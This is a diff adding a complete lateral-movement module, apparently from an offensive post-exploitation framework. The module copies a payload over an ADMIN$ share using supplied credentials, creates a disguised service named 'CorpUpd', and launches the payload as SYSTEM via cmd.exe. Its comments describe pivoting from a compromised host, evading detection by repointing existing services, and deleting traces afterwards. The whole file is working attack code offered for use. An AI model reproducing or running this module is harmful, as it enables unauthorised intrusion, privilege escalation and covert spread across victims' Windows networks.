@@ -1,0 +1,447 @@
+# scm_exec.cube - lateral movement job (psexec-like, pattern "sc create binpath=cmd"):
+#
+#   (1) WNetAddConnection2W  \\host\IPC$ then \\host\ADMIN$ with explicit creds
+#   (2) CopyFileW            local_exe -> \\host\ADMIN$\Temp\<remote_name>
+#                             (reminder: ADMIN$ == C:\Windows\ on the target)
+#   (3) OpenSCManagerW(\\host)  -> remote SCM handle
+#   (4) CreateServiceW (NATIVE FFI, 13 arguments):
+#         name "CorpUpd", type SERVICE_WIN32_OWN_PROCESS, start SERVICE_DEMAND_START,
+#         error SERVICE_ERROR_NORMAL, binpath = C:\Windows\System32\cmd.exe /c start
+#         "" C:\Windows\Temp\<remote_name>, LocalSystem (lpServiceStartName=NULL).
+#         NB: possible since the cuber patch commit 658c45d
+#         "ffi: raise the native call cap from 10 to 16 arguments"
+#         (BCVM_FFI_MAX_ARGS=16, cf cuber-demo/patches/patch-ffi-16-args.patch);
+#         before this patch the FFI capped at 10 args and step 4 went through
+#         remote sc.exe (fallback now REMOVED).
+#   (4b) verification: OpenServiceW + QueryServiceStatus (struct SERVICE_STATUS)
+#         -> the service must exist in the STOPPED state (1).
+#   (5) StartServiceW: the SCM starts cmd.exe *as SYSTEM*; cmd.exe "start"s the
+#         payload then exits; the SCM complains (no StartServiceCtrlDispatcher,
+#         dispatcher timeout ~30-45 s, possible eventlog 1053) BUT the child
+#         process (the payload, DETACHED by start) stays alive as SYSTEM.
+#         WARNING: the payload must NOT be a service exe (no SCM dispatcher),
+#         this is the classic sc create ... binpath= cmd.exe /c start ... pattern.
+#   (6) SCM timeout warning + optional cleanup (arg cleanup=yes):
+#         wait wait_s (default 35 s), then DeleteService + DeleteFileW(ADMIN$
+#         \Temp\...) + WNetCancelConnection2W.
+#
+# Usage (job args):
+#   scm_exec.bc <host> <user DOMAIN\x> <pass> <local_exe> <remote_name> [cleanup=yes|no] [wait_s=35]
+#
+# Example:
+#   runbc modules/scm_exec.bc 10.5.10.10 CORP\svc_admin 'Passw0rd!' C:\ProgramData\k\cuber_x.exe cuber_x.exe no
+#   (cleanup=no keeps the SMB session open + the service in place)
+#   runbc modules/scm_exec.bc 10.5.10.10 CORP\svc_admin 'Passw0rd!' C:\ProgramData\k\cuber_x.exe cuber_x.exe yes 35
+#   (create + start + delete after the SCM dispatcher timeout)
+#
+# TEST mode (host == "local"): skips the SMB steps (1)/(2) and works on the
+# PIVOT MACHINE'S OWN SCM (OpenSCManagerW(NULL)) - validates the chain
+# (4)/(4b)/(5)/(6) under wine or on the compromised host without a remote target.
+# Example: ./build_win/cuber.exe scm_exec.bc local x x x cuber_x_test.exe yes 5
+#
+# Bonus available since the FFI patch (not coded, cf README): ChangeServiceConfigW
+# (11 args) can repoint the binpath of an EXISTING service - stealthier than
+# creating a brand-new service.
+#
+# Compile (job namespace):
+#   python3 tools/cube_lang.py modules/scm_exec.cube -o modules/scm_exec.bc \
+#       --pid-base 3000 --helper-base 6000
+# REQUIRED: runner built WITH patch 658c45d (BCVM_FFI_MAX_ARGS 16), otherwise
+#   the CreateServiceW call (13 args) fails (n > 10) and the job aborts at (4).
+#
+# META name: scm_exec
+# META desc: psexec-like: SMB+ADMIN$ copy, CreateServiceW+StartServiceW, payload runs as SYSTEM
+# META platform: windows
+# META pack: lat
+# META arg: host "target host ('local' = this machine's SCM, test mode)" required
+# META arg: user "DOMAIN\\user with admin rights on the target, '-' = current token context" required
+# META arg: pass "account password, '-' with user='-'" required secret
+# META arg: local_exe "LOCAL payload path copied to ADMIN$\\Temp" required
+# META arg: remote_name "file name given to the payload on the target" required
+# META arg: cleanup "delete service+payload and close SMB sessions after the SCM timeout" default=no choices=yes,no
+# META arg: wait_s "seconds to wait for the SCM dispatcher timeout before cleanup" default=35
+
+#import types
+
+lib("mpr.dll")
+extern("DWORD WNetAddConnection2W(NETRESOURCEW* lpNetResource, LPCWSTR lpPassword, LPCWSTR lpUserName, DWORD dwFlags)")
+extern("DWORD WNetCancelConnection2W(LPCWSTR lpName, DWORD dwFlags, BOOL fForce)")
+lib("kernel32.dll")
+extern("BOOL WINAPI CopyFileW(LPCWSTR lpExistingFileName, LPCWSTR lpNewFileName, BOOL bFailIfExists)")
+extern("BOOL WINAPI DeleteFileW(LPCWSTR lpFileName)")
+extern("DWORD GetLastError()")
+lib("advapi32.dll")
+extern("SC_HANDLE WINAPI OpenSCManagerW(LPCWSTR lpMachineName, LPCWSTR lpDatabaseName, DWORD dwDesiredAccess)")
+extern("SC_HANDLE WINAPI CreateServiceW(SC_HANDLE hSCManager, LPCWSTR lpServiceName, LPCWSTR lpDisplayName, DWORD dwDesiredAccess, DWORD dwServiceType, DWORD dwStartType, DWORD dwErrorControl, LPCWSTR lpBinaryPathName, LPCWSTR lpLoadOrderGroup, LPDWORD lpdwTagId, LPCWSTR lpDependencies, LPCWSTR lpServiceStartName, LPCWSTR lpPassword)")
+extern("SC_HANDLE WINAPI OpenServiceW(SC_HANDLE hSCManager, LPCWSTR lpServiceName, DWORD dwDesiredAccess)")
+# NB: QueryServiceStatus (ANSI variant) is used because it exists on Windows
+# AND in wine's advapi32 (wine does not export QueryServiceStatusW); the
+# SERVICE_STATUS struct holds no strings => identical behavior.
+extern("BOOL WINAPI QueryServiceStatus(SC_HANDLE hService, SERVICE_STATUS* lpServiceStatus)")
+extern("BOOL WINAPI StartServiceW(SC_HANDLE hService, DWORD dwNumServiceArgs, LPCWSTR* lpServiceArgVectors)")
+extern("BOOL WINAPI DeleteService(SC_HANDLE hService)")
+extern("BOOL WINAPI CloseServiceHandle(SC_HANDLE hSCObject)")
+
+struct("""
+NETRESOURCEW le pack=8:
+  dwScope u32
+  dwType u32
+  dwDisplayType u32
+  dwUsage u32
+  lpLocalName ptr
+  lpRemoteName ptr
+  lpComment ptr
+  lpProvider ptr
+""")
+
+struct("""
+SERVICE_STATUS le pack=4:
+  dwServiceType u32
+  dwCurrentState u32
+  dwControlsAccepted u32
+  dwWin32ExitCode u32
+  dwServiceSpecificExitCode u32
+  dwCheckPoint u32
+  dwWaitHint u32
+""")
+
+SC_MANAGER_ALL_ACCESS = 0xF003F
+SERVICE_ALL_ACCESS = 0xF01FF
+SERVICE_WIN32_OWN_PROCESS = 0x10
+SERVICE_DEMAND_START = 3
+SERVICE_ERROR_NORMAL = 1
+SVC_QUERY_STATUS = 4
+SVC_NAME = "CorpUpd"
+
+
+def sc2_mount_share(host, share, user, passwd):
+    # step (1): mounts \\host\<share> with creds; returns the WNet code (0=OK), 6 = FFI fault
+    sc2_remote = "\\\\" + host + "\\" + share
+    sc2_nr = NETRESOURCEW.new()
+    NETRESOURCEW.dwScope(sc2_nr, 0)
+    if share == "IPC$":
+        NETRESOURCEW.dwType(sc2_nr, 0)
+    else:
+        NETRESOURCEW.dwType(sc2_nr, 1)
+    NETRESOURCEW.dwDisplayType(sc2_nr, 0)
+    NETRESOURCEW.dwUsage(sc2_nr, 0)
+    NETRESOURCEW.lpLocalName(sc2_nr, 0)
+    NETRESOURCEW.lpComment(sc2_nr, 0)
+    NETRESOURCEW.lpProvider(sc2_nr, 0)
+    sc2_rb = enc.utf16lez(sc2_remote)
+    sc2_rm = mem.new(bytes.len(sc2_rb))
+    mem.write(sc2_rm, 0, sc2_rb)
+    NETRESOURCEW.lpRemoteName(sc2_nr, mem.ptr(sc2_rm))
+    sc2_u_in = user
+    sc2_p_in = passwd
+    if user == "-":
+        sc2_u_in = 0          # NULL creds = current token context (kerberos/SSPI)
+    if passwd == "-":
+        sc2_p_in = 0
+    sc2_err = WNetAddConnection2W(mem.ptr(sc2_nr), sc2_p_in, sc2_u_in, 0)
+    if istype(sc2_err, types.INT):
+        if sc2_err == 0:
+            print("[scm_exec] (1) OK   ", sc2_remote, " (user=", user, ")")
+        else:
+            print("[scm_exec] (1) FAIL", sc2_remote, " err=", sc2_err, " GetLastError=", ffi.last_err())
+        return sc2_err
+    print("[scm_exec] (1) FFI fault on ", sc2_remote, " ffi_last_err=", ffi.last_err())
+    return 6
+
+
+def sc2_create_service(c_hscm, c_name, c_display, c_access, c_type, c_start, c_errctl, c_bin, c_group, c_tagid, c_deps, c_startname, c_pw):
+    # step (4): native FFI CreateServiceW, 13 arguments (possible since the
+    # BCVM_FFI_MAX_ARGS=16 patch, commit 658c45d). Returns the handle or 0.
+    return CreateServiceW(c_hscm, c_name, c_display, c_access, c_type, c_start, c_errctl, c_bin, c_group, c_tagid, c_deps, c_startname, c_pw)
+
+
+def sc2_svc_state_text(state):
+    if state == 1:
+        return "STOPPED"
+    if state == 2:
+        return "START_PENDING"
+    if state == 3:
+        return "STOP_PENDING"
+    if state == 4:
+        return "RUNNING"
+    if state == 5:
+        return "CONTINUE_PENDING"
+    if state == 6:
+        return "PAUSED"
+    if state == 7:
+        return "PAUSE_PENDING"
+    return "UNKNOWN STATE"
+
+
+def sc2_query_service(q_hscm, q_name):
+    # step (4b): OpenServiceW(QUERY_STATUS) + QueryServiceStatus (struct).
+    # returns the state (int), or 999 = service not found.
+    q_h = OpenServiceW(q_hscm, q_name, SVC_QUERY_STATUS)
+    if istype(q_h, types.INT):
+        if q_h == 0:
+            print("[scm_exec] (4b) OpenServiceW FAIL, GetLastError=", ffi.last_err(), " (service missing?)")
+            return 999
+    else:
+        print("[scm_exec] (4b) FFI fault OpenServiceW")
+        return 999
+    q_st = SERVICE_STATUS.new()
+    q_ok = QueryServiceStatus(q_h, mem.ptr(q_st))
+    if istype(q_ok, types.INT):
+        if q_ok != 0:
+            q_state = SERVICE_STATUS.dwCurrentState(q_st)
+            print("[scm_exec] (4b) QueryServiceStatus: state=", q_state, " (", sc2_svc_state_text(q_state), ")")
+            CloseServiceHandle(q_h)
+            return q_state
+        print("[scm_exec] (4b) QueryServiceStatus FAIL, GetLastError=", ffi.last_err())
+    else:
+        print("[scm_exec] (4b) FFI fault QueryServiceStatus")
+    CloseServiceHandle(q_h)
+    return 998
+
+
+def sc2_wait_scm_timeout(wait_s):
+    # step (6): wait out the SCM dispatcher timeout before DeleteService
+    print("[scm_exec] (6) WARNING: the SCM keeps the cmd.exe")
+    print("[scm_exec]     'service' process alive ~30-45 s waiting for StartServiceCtrlDispatcher.")
+    print("[scm_exec]     DeleteService must wait out this timeout (otherwise SERVICE_MARKED_FOR_DELETE 1072).")
+    sc2_w_done = 0
+    while sc2_w_done < wait_s:
+        time.sleep(5)
+        sc2_w_done = sc2_w_done + 5
+        if sc2_w_done > wait_s:
+            sc2_w_done = wait_s
+        print("[scm_exec]     waited: ", sc2_w_done, "s / ", wait_s, "s")
+    return 0
+
+
+def main():
+    config.set("POLY", "FFI", 1)
+    config.set("POLY", "PROC", 1)
+
+    if args.count() < 5:
+        print("usage: scm_exec <host> <user DOMAIN\\x> <pass> <local_exe> <remote_name> [cleanup=yes|no] [wait_s=35]")
+        print("       host='local' => TEST mode on the pivot machine's SCM (steps 1/2 skipped)")
+        return 1
+
+    lp_host = args.get(0)
+    lp_user = args.get(1)
+    lp_passwd = args.get(2)
+    lp_local_exe = args.get(3)
+    lp_remote_name = args.get(4)
+    lp_cleanup = "no"
+    if args.count() >= 6:
+        lp_cleanup = args.get(5)
+    lp_wait_s = 35
+    if args.count() >= 7:
+        lp_wait_s = args.get_int(6, 35)
+
+    lp_local_mode = 0
+    if lp_host == "local":
+        lp_local_mode = 1
+
+    lp_dst_unc = "\\\\" + lp_host + "\\ADMIN$\\Temp\\" + lp_remote_name
+    lp_dst_win = "C:\\Windows\\Temp\\" + lp_remote_name   # ADMIN$ == C:\Windows
+    lp_binpath = "C:\\Windows\\System32\\cmd.exe /c start \"\" " + lp_dst_win
+
+    print("=== scm_exec: target ", lp_host, " user=", lp_user, " ===")
+    if lp_local_mode == 1:
+        print("=== TEST MODE: LOCAL SCM (pivot machine), SMB steps skipped ===")
+    print("[scm_exec] payload local :", lp_local_exe)
+    print("[scm_exec] destination   : ", lp_dst_unc, " (== ", lp_dst_win, " )")
+    print("[scm_exec] binpath      : ", lp_binpath)
+    print("[scm_exec] service      : ", SVC_NAME, " (OWN_PROCESS, DEMAND_START, LocalSystem)")
+    print("")
+
+    # ------------------------------------------------------------------ (1)
+    if lp_local_mode == 1:
+        print("[scm_exec] --- step 1: SKIPPED (local mode) ---")
+    else:
+        print("[scm_exec] --- step 1: SMB sessions (WNet) ---")
+        sc2_r1 = calltry(sc2_mount_share, lp_host, "IPC$", lp_user, lp_passwd)
+        if istype(sc2_r1, types.INT):
+            if sc2_r1 != 0:
+                print("[scm_exec] FAIL step 1 (IPC$) - abort")
+                return 1
+        else:
+            print("[scm_exec] VM error step 1: ", geterr(), " ", sys.errstr(geterr()))
+            return 1
+        sc2_r1b = calltry(sc2_mount_share, lp_host, "ADMIN$", lp_user, lp_passwd)
+        if istype(sc2_r1b, types.INT):
+            if sc2_r1b != 0:
+                print("[scm_exec] FAIL step 1 (ADMIN$) - abort (local admin required)")
+                return 1
+        else:
+            print("[scm_exec] VM error step 1 (ADMIN$): ", geterr())
+            return 1
+
+    # ------------------------------------------------------------------ (2)
+    if lp_local_mode == 1:
+        print("[scm_exec] --- step 2: SKIPPED (local mode) ---")
+    else:
+        print("[scm_exec] --- step 2: payload copy (CopyFileW) ---")
+        lp_cp = CopyFileW(lp_local_exe, lp_dst_unc, 0)
+        if istype(lp_cp, types.INT):
+            if lp_cp == 1:
+                print("[scm_exec] (2) OK: payload copied -> ", lp_dst_unc)
+            else:
+                print("[scm_exec] (2) FAIL CopyFileW, GetLastError=", ffi.last_err(), " - abort")
+                return 1
+        else:
+            print("[scm_exec] (2) FFI fault CopyFileW, ffi_last_err=", ffi.last_err(), " - abort")
+            return 1
+
+    # ------------------------------------------------------------------ (3)
+    print("[scm_exec] --- step 3: SCM handle (OpenSCManagerW) ---")
+    if lp_local_mode == 1:
+        lp_hscm = OpenSCManagerW(0, 0, SC_MANAGER_ALL_ACCESS)
+    else:
+        lp_hscm = OpenSCManagerW("\\\\" + lp_host, 0, SC_MANAGER_ALL_ACCESS)
+    if istype(lp_hscm, types.INT):
+        if lp_hscm != 0:
+            print("[scm_exec] (3) OK: handle SCM = ", lp_hscm)
+        else:
+            print("[scm_exec] (3) FAIL OpenSCManagerW, GetLastError=", ffi.last_err(), " - abort")
+            return 1
+    else:
+        print("[scm_exec] (3) FFI fault OpenSCManagerW, ffi_last_err=", ffi.last_err(), " - abort")
+        return 1
+
+    # ------------------------------------------------------------------ (4)
+    print("[scm_exec] --- step 4: CreateServiceW (native FFI, 13 args) ---")
+    # 13 args: hSCM, name, display, SERVICE_ALL_ACCESS, OWN_PROCESS, DEMAND_START,
+    # ERROR_NORMAL, binpath, group=NULL, tagId=NULL(NULL=ok), deps=NULL,
+    # startName=NULL(LocalSystem), password=NULL
+    lp_hsvc_created = calltry(sc2_create_service, lp_hscm, SVC_NAME, SVC_NAME,
+                              SERVICE_ALL_ACCESS, SERVICE_WIN32_OWN_PROCESS,
+                              SERVICE_DEMAND_START, SERVICE_ERROR_NORMAL,
+                              lp_binpath, 0, 0, 0, 0, 0)
+    if istype(lp_hsvc_created, types.INT):
+        if lp_hsvc_created != 0:
+            print("[scm_exec] (4) OK: service ", SVC_NAME, " created (handle=", lp_hsvc_created, ")")
+            CloseServiceHandle(lp_hsvc_created)
+        else:
+            lp_cs_lasterr = ffi.last_err()
+            if lp_cs_lasterr == 1073:
+                # ERROR_SERVICE_EXISTS: leftover from a previous run -> REUSE the
+                # service as is (cleanup=yes on this run can delete it)
+                print("[scm_exec] (4) 1073 ERROR_SERVICE_EXISTS: service already present, reused (cleanup=yes will delete it)")
+            else:
+                if lp_cs_lasterr == 1072:
+                    print("[scm_exec]     1072 ERROR_SERVICE_MARKED_FOR_DELETE: previous cleanup incomplete")
+                print("[scm_exec] (4) FAIL CreateServiceW GetLastError=", lp_cs_lasterr, " - abort")
+                CloseServiceHandle(lp_hscm)
+                return 1
+    else:
+        print("[scm_exec] (4) FAIL FFI/VM CreateServiceW: ", geterr(), " ", sys.errstr(geterr()))
+        print("[scm_exec]     (runner must be built WITH the BCVM_FFI_MAX_ARGS=16 patch, commit 658c45d)")
+        CloseServiceHandle(lp_hscm)
+        return 1
+
+    # ------------------------------------------------------------------ (4b)
+    print("[scm_exec] --- step 4b: verification (OpenServiceW + QueryServiceStatus) ---")
+    sc2_q_state = calltry(sc2_query_service, lp_hscm, SVC_NAME)
+    if istype(sc2_q_state, types.INT):
+        if sc2_q_state == 1:
+            print("[scm_exec] (4b) OK: service present in the STOPPED state")
+        else:
+            print("[scm_exec] (4b) unexpected state (does the service exist?) - continuing carefully")
+    else:
+        print("[scm_exec] (4b) query VM error: ", geterr())
+
+    # ------------------------------------------------------------------ (5)
+    print("[scm_exec] --- step 5: start (StartServiceW) ---")
+    print("[scm_exec]     REMINDER: the service process = C:\\Windows\\System32\\cmd.exe (as SYSTEM).")
+    print("[scm_exec]     cmd.exe launches the payload via 'start' (DETACHED child) then exits:")
+    print("[scm_exec]     the SCM will complain (dispatcher timeout, possible eventlog 1053)")
+    print("[scm_exec]     but the child process (the payload) stays alive as SYSTEM.")
+    lp_hsvc = OpenServiceW(lp_hscm, SVC_NAME, SERVICE_ALL_ACCESS)
+    if istype(lp_hsvc, types.INT):
+        if lp_hsvc != 0:
+            print("[scm_exec] (5) handle service = ", lp_hsvc)
+        else:
+            print("[scm_exec] (5) FAIL OpenServiceW, GetLastError=", ffi.last_err(), " - abort")
+            CloseServiceHandle(lp_hscm)
+            return 1
+    else:
+        print("[scm_exec] (5) FFI fault OpenServiceW - abort")
+        CloseServiceHandle(lp_hscm)
+        return 1
+    sc2_started_ok = 0
+    lp_started = StartServiceW(lp_hsvc, 0, 0)
+    if istype(lp_started, types.INT):
+        if lp_started != 0:
+            print("[scm_exec] (5) OK: StartServiceW started cmd.exe (SYSTEM) -> payload started")
+            print("[scm_exec]     the SCM dispatcher timeout is ASYNCHRONOUS: a possible 1053 in the eventlog is NORMAL")
+            sc2_started_ok = 1
+        else:
+            lp_start_err = ffi.last_err()
+            if lp_start_err == 1053:
+                print("[scm_exec] (5) StartServiceW err 1053: process did not call the dispatcher (EXPECTED here)")
+                print("[scm_exec]     the payload is launched by cmd.exe before the SCM kills it: it survives (SYSTEM)")
+                sc2_started_ok = 1
+            else:
+                if lp_start_err == 1460:
+                    print("[scm_exec] (5) err 1460 dispatcher timeout: EXPECTED with binpath=cmd, payload relaunched by cmd before")
+                    sc2_started_ok = 1
+                else:
+                    print("[scm_exec] (5) FAIL StartServiceW GetLastError=", lp_start_err, " - check binpath")
+    else:
+        print("[scm_exec] (5) FFI fault StartServiceW - abort")
+        CloseServiceHandle(lp_hsvc)
+        CloseServiceHandle(lp_hscm)
+        return 1
+
+    # ------------------------------------------------------------------ (6)
+    if sc2_started_ok == 1:
+        print("[scm_exec] (6) RESULT: SYSTEM execution achieved (payload: ", lp_dst_win, ")")
+        if lp_local_mode == 1:
+            print("[scm_exec]     (TEST MODE: that was the pivot machine's local SCM - no real target)")
+    CloseServiceHandle(lp_hsvc)
+
+    if lp_cleanup == "yes":
+        print("[scm_exec] --- step 6: cleanup requested (cleanup=yes) ---")
+        sc2_wait_scm_timeout(lp_wait_s)
+        print("[scm_exec] service state before DeleteService:")
+        sc2_q_state2 = calltry(sc2_query_service, lp_hscm, SVC_NAME)
+        if istype(sc2_q_state2, types.INT):
+            print("[scm_exec]     state=", sc2_q_state2, " (", sc2_svc_state_text(sc2_q_state2), ")")
+        print("[scm_exec] DeleteService on ", SVC_NAME, " ...")
+        lp_hsvc2 = OpenServiceW(lp_hscm, SVC_NAME, SERVICE_ALL_ACCESS)
+        if istype(lp_hsvc2, types.INT):
+            if lp_hsvc2 != 0:
+                lp_del = DeleteService(lp_hsvc2)
+                if istype(lp_del, types.INT):
+                    if lp_del != 0:
+                        print("[scm_exec] OK: service marked for deletion (DeleteService=1)")
+                    else:
+                        print("[scm_exec] DeleteService FAIL GetLastError=", ffi.last_err(),
+                              " (1072=still alive/locked, retry after kill)")
+                CloseServiceHandle(lp_hsvc2)
+            else:
+                print("[scm_exec] OpenServiceW (cleanup) FAIL GetLastError=", ffi.last_err())
+        else:
+            print("[scm_exec] FFI fault OpenServiceW (cleanup)")
+        CloseServiceHandle(lp_hscm)
+        if lp_local_mode == 0:
+            lp_rm = DeleteFileW(lp_dst_unc)
+            if istype(lp_rm, types.INT):
+                if lp_rm == 1:
+                    print("[scm_exec] OK: remote payload deleted (", lp_dst_unc, ")")
+                else:
+                    print("[scm_exec] DeleteFileW GetLastError=", ffi.last_err(),
+                          " (payload may be locked by the living process: normal)")
+            WNetCancelConnection2W("\\\\" + lp_host + "\\IPC$", 0, 1)
+            WNetCancelConnection2W("\\\\" + lp_host + "\\ADMIN$", 0, 1)
+            print("[scm_exec] cleanup done (service deleted, payload removed, connections closed)")
+        else:
+            print("[scm_exec] cleanup done (local mode: service removed from the pivot SCM)")
+    else:
+        print("[scm_exec] (6) cleanup NOT requested (cleanup absent / no).")
+        print("[scm_exec]     - SMB session left open (remote mode), service still in place")
+        print("[scm_exec]     - rerun later: scm_exec ... cleanup=yes (or sc delete \\\\", "? ", SVC_NAME, ")")
+        CloseServiceHandle(lp_hscm)
+
+    print("=== scm_exec: done ===")
+    return 0
+
+main()
